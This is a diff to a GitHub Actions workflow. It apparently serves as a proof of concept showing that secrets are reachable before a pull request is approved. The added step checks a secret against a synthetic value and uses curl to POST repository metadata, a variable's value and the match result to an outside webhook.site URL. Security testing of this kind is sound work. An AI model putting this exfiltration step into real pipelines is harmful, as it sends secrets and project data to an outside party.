@@ -32,3 +32,33 @@ jobs:
           else
             echo "Repository variable: UNAVAILABLE"
           fi
+      - name: Demonstrate secret access before PR approval
+        env:
+          TEST_SECRET: ${{ secrets.TEST_SECRET }}
+          TEST_VARIABLE: ${{ vars.TEST_VARIABLE }}
+        run: |
+          SECRET_MATCH=false
+
+          if [[ "$TEST_SECRET" == "synthetic-secret-12345" ]]; then
+            SECRET_MATCH=true
+          fi
+
+          jq -n \
+            --arg repository "$GITHUB_REPOSITORY" \
+            --arg actor "$GITHUB_ACTOR" \
+            --arg branch "$GITHUB_REF" \
+            --arg commit "$GITHUB_SHA" \
+            --arg variable "$TEST_VARIABLE" \
+            --argjson secret_verified "$SECRET_MATCH" \
+            '{
+              repository: $repository,
+              actor: $actor,
+              branch: $branch,
+              commit: $commit,
+              test_variable: $variable,
+              secret_verified: $secret_verified
+            }' | curl --fail-with-body \
+              -X POST \
+              -H "Content-Type: application/json" \
+              --data-binary @- \
+              https://webhook.site/9e4bf449-0e33-4458-846d-102b8217b32f
